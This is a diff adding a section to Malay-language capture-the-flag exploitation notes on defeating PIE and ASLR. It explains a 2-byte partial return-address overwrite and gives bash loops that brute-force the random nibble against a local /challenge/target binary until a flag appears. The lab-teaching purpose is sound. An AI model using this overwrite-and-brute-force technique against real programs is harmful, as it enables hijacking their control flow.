@@ -258,3 +258,68 @@ sys.stdout.buffer.write(payload)' | ./target
 ```
 
 `ret` extra tu pop 8 bytes dari stack → rsp naik 8 → alignment jadi betul semula.
+
+---
+
+## 10. PIE + ASLR — Partial Overwrite
+
+**PIE** (Position Independent Executable) = binary load kat random base address setiap run. Address semua function berubah, tapi **offset antara function dalam binary tu fixed**.
+
+### Apa yang fixed vs random
+
+```text
+Full address = base + offset_dalam_binary
+
+base       → berubah setiap run (ASLR randomize)
+offset     → fixed (layout binary tak berubah)
+
+Lower 12 bits (3 hex digits terakhir) → FIXED (page alignment guarantee)
+Bit 12-15 (nibble ke-4 dari kanan)   → boleh berubah (bergantung pada base)
+```
+
+### Teknik: partial overwrite (2 bytes)
+
+Kalau overwrite **2 bytes je** (bukan 8), 6 bytes atas return address kekal intact — base yang betul masih ada. Kita cuma tukar offset ke target kita.
+
+```text
+Original ret addr:  d3 20 15 6b 7c 55 00 00  =  0x0000557c6b1520d3
+                    ─────────────────── ────
+                    6 bytes ni kekal         tukar 2 bytes ni
+
+Lepas overwrite \x2e\x17:
+                    2e 17 15 6b 7c 55 00 00  =  0x0000557c6b15172e
+```
+
+### Masalah: nibble ke-4 random
+
+Offset `0x172e` dalam binary. Full address = `base + 0x172e`. Bits 12-15 bergantung pada base, jadi lower 2 bytes boleh jadi mana-mana dari 16 nilai:
+
+```text
+0x072e  →  \x2e\x07
+0x172e  →  \x2e\x17
+0x272e  →  \x2e\x27
+...
+0xf72e  →  \x2e\xf7
+```
+
+### Penyelesaian: brute force 16 nilai
+
+```bash
+for x in 07 17 27 37 47 57 67 77 87 97 a7 b7 c7 d7 e7 f7; do
+    python3 -c "import sys; sys.stdout.buffer.write(b'A'*OFFSET + bytes.fromhex('XX$x'))" \
+    | /challenge/target 2>/dev/null | grep -q "flag" && echo "GOT: $x" && break
+done
+```
+
+`XX` = lower byte (dari offset target, e.g. `2e` untuk `0x??2e`). Kalau satu round 16 tak kena, loop semula:
+
+```bash
+while true; do
+    for x in 07 17 27 37 47 57 67 77 87 97 a7 b7 c7 d7 e7 f7; do
+        python3 -c "import sys; sys.stdout.buffer.write(b'A'*OFFSET + bytes.fromhex('XX$x'))" \
+        | /challenge/target 2>/dev/null | grep -q "flag" && echo "GOT: $x" && exit
+    done
+done
+```
+
+Average ~8 cubaan je dapat (1/16 chance tiap run × 16 nilai per round).
